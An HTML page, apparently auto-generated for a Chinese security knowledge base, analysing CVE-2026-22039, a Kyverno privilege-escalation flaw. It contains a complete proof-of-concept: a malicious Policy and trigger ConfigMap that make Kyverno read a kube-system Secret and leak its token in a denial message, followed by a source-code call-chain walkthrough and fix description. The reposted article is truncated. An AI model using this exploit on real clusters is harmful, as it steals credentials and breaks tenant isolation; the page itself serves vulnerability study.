@@ -1,0 +1,262 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CVE-2026-22039：Kyverno 跨命名空间权限提升精解 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CVE-2026-22039：Kyverno 跨命名空间权限提升精解</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-31
+ · 作者：waxia · <a href="https://xz.aliyun.com/news/91558" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：权限提升        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：CVE-2026-22039 是云原生策略引擎 Kyverno 中的关键授权边界绕过漏洞，CVSS 评分高达 9.9（严重级）。Kyverno 是 Kubernetes 生态中广泛使用的策略引擎，其准入控制器以较高权限的 ServiceAccount 身份运行。该漏洞存在于 1.16.3 和 1.15.3 之前的版本，任何有权创建命名空间策略的认证用户均可利用，将自身权限提升至 Kyverno 准入控制器的 RBAC 权限水平。
+
+时间线：漏洞影响版本为 &lt;1.16.3 与 &lt;1.15.3；官方在 1.16.3 和 1.15.3 版本中发布补丁（修复 commit：eba60fa856c781bcb9c3be066061a3df03ae4e3e，安全通告 GHSA-8p9x-46gm-qfx2）；文章发布于 2026-01-31。
+
+攻击原理：漏洞根源在于命名空间级 Policy 的 apiCall 上下文条目中，解析后的 urlPath 通过 Kyverno 准入控制器 ServiceAccount 执行，且未强制请求限定在策略所在命名空间。代码层面，NewAPILoader 与 apiCall 结构体均缺少 policyNamespace 参数/字段，Fetch() 执行 API 调用时无命名空间边界校验；同时 urlPath 支持 JMESPath 变量替换，攻击者可通过请求对象注解控制最终请求路径，使 Kyverno 以其高权限身份执行任意 Kubernetes API 请求，实现从命名空间级权限到集群级权限的越权提升。
+
+攻击详情：攻击分两步构造——第一步，攻击者创建恶意 Policy，在 context 中定义 apiCall，urlPath 使用变量注入（{{request.object.metadata.annotations.target_ns}} 与 {{request.object.metadata.annotations.target_name}}）指向目标命名空间的 Secret，并通过 validate 消息回显窃取的数据；第二步，创建带恶意注解（target_ns=kube-system、target_name=admin-token）的触发 ConfigMap。后端调用链为：Kubernetes API Server 调用 Kyverno webhook → registerWebhookHandlersWithAll 注册的 ValidationHandler → buildPolicyContextFromAdmissionRequest 构建策略上下文 → engine.Validate 逐策略执行 → ContextLoader 创建 APILoader（缺少 policyNamespace）→ apiCall.Fetch() 中 SubstituteAllInType 完成变量替换，攻击者注解值被替换为 /api/v1/namespaces/kube-system/secrets/admin-token → executor.executeK8sAPICall 通过 RawAbsPath 以 Kyverno ServiceAccount 身份执行请求 → 窃取的 Secret 数据经拒绝消息（Stolen secret: {{leakedSecret}}）返回给攻击者。
+
+攻击特征：1）权限提升路径清晰——攻击者的 ServiceAccount 权限被直接提升为 Kyverno 准入控制器 ServiceAccount 的 RBAC 权限；2）打破 Kubernetes 命名空间隔离，实现跨命名空间读取（ConfigMaps 及 RBAC 允许的 Secret）；3）通过上下文变量替换控制 urlPath，可实现集群范围或跨命名空间写入（如创建 ClusterPolicy）；4）攻击门槛低，仅需命名空间 Policy 与 ConfigMap 的常规创建权限，无需内存破坏或复杂漏洞利用链；5）属于授权边界绕过/逻辑类漏洞，而非传统内存安全漏洞；6）修复方案为在 contextloaderfactory 中传递策略命名空间、APICall 实例接收并存储 policyNamespace 参数，并在 Fetch() 中新增正则表达式路径验证逻辑，确保命名空间策略只能访问相同命名空间的资源，从根本上阻断跨命名空间权限提升路径。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T23:17:13</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">漏洞描述
+Kyverno 是一个为云原生平台工程团队设计的策略引擎。1.16.3 和 1.15.3 之前的版本在命名空格的 Kyverno Policy apiCall 中设有关键授权边界绕过。解析后的“urlPath”通过Kyverno准入控制器ServiceAccount执行，且不强制请求仅限于策略命名空间。因此，任何有权限创建命名空间策略的认证用户都可以让 Kyverno 使用其准入控制器身份执行 Kubernetes API 请求，针对该 ServiceAccount RBAC 允许的任何 API 路径。这打破了命名空间隔离，允许跨命名空间读取（例如，ConfigMaps 以及允许的 Secret），并通过上下文变量替换控制 urlPath，实现集群范围或跨命名空间写入（例如创建 ClusterPolicy）。1.16.3 和 1.15.3 版本包含该漏洞的补丁。
+漏洞影响
+评分：9.9
+影响：
+&lt;1.16.3, &lt;1.15.3
+漏洞分析
+攻击构造
+# 1. 创建恶意Policy
+apiVersion: kyverno.io/v1
+kind: Policy
+metadata:
+  name: malicious-policy
+  namespace: default  
+spec:
+  validationFailureAction: Enforce
+  rules:
+  - name: exploit-apiCall
+    match:
+      resources:
+        kinds: [ConfigMap]
+    context:
+    - name: leakedSecret
+      apiCall:
+        #  利用变量注入
+        urlPath: &#34;/api/v1/namespaces/{{request.object.metadata.annotations.target_ns}}/secrets/{{request.object.metadata.annotations.target_name}}&#34;
+        method: GET
+        jmesPath: &#34;data.token&#34;
+    validate:
+      message: &#34;Stolen secret: {{leakedSecret}}&#34;
+      deny: {}
+
+# 2. 触发策略执行的ConfigMap 
+apiVersion: v1
+kind: ConfigMap
+metadata:
+  name: trigger-exploit
+  namespace: default
+  annotations:
+    target_ns: &#34;kube-system&#34;    
+    target_name: &#34;admin-token&#34;   
+data:
+  dummy: &#34;value&#34;
+后端调用链
+攻击者创建恶意Policy——&gt;攻击者创建触发ConfigMap——&gt;Kubernetes API Server调用Kyverno webhook
+pkg/webhooks/server.go
+registerWebhookHandlersWithAll(
+		mux,
+		&#34;VALIDATE&#34;,
+		config.ValidatingWebhookServicePath,
+		resourceHandlers.Validation,
+		func(handler handlers.AdmissionHandler) handlers.HttpHandler {
+			return handler.
+				WithFilter(configuration).
+				WithProtection(toggle.FromContext(ctx).ProtectManagedResources()).
+				WithDump(debugModeOpts.DumpPayload).
+				WithTopLevelGVK(discovery).
+				WithRoles(rbLister, crbLister).
+				WithMetrics(resourceLogger, metricsConfig.Config(), metrics.WebhookValidating).
+				WithAdmission(resourceLogger.WithName(&#34;validate&#34;))
+		},
+	)
+注册路由走到ValidationHandler
+pkg/webhooks/resource/validation.go
+policyContext, err := v.buildPolicyContextFromAdmissionRequest(logger, request, policies)
+创建策略上下文
+for _, policy := range policies {
+		tracing.ChildSpan(
+			ctx,
+			&#34;pkg/webhooks/resource/validate&#34;,
+			fmt.Sprintf(&#34;POLICY %s/%s&#34;, policy.GetNamespace(), policy.GetName()),
+			func(ctx context.Context, span trace.Span) {
+				policyContext := policyContext.WithPolicy(policy)
+				if policy.GetSpec().GetFailurePolicy(ctx) == kyvernov1.Fail {
+					failurePolicy = kyvernov1.Fail
+				}
+对每个策略执行验证，这里是漏洞的触发入口
+engineResponse := v.engine.Validate(ctx, policyContext)
+调用Engine.Validate()
+if blocked {
+		logger.V(4).Info(&#34;admission request blocked&#34;)
+		return false, webhookutils.GetBlockedMessages(engineResponses), nil, engineResponses
+	}
+构造拒绝消息，泄露的敏感信息就在这里被返回
+pkg/engine/engine.go
+if internal.MatchPolicyContext(logger, e.client, policyContext, e.configuration) {
+		policyResponse := e.validate(ctx, logger, policyContext)
+		response = response.WithPolicyResponse(policyResponse)
+	}
+调用内部validate方法
+跳到invokeRuleHandler
+contextLoader := e.Co
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
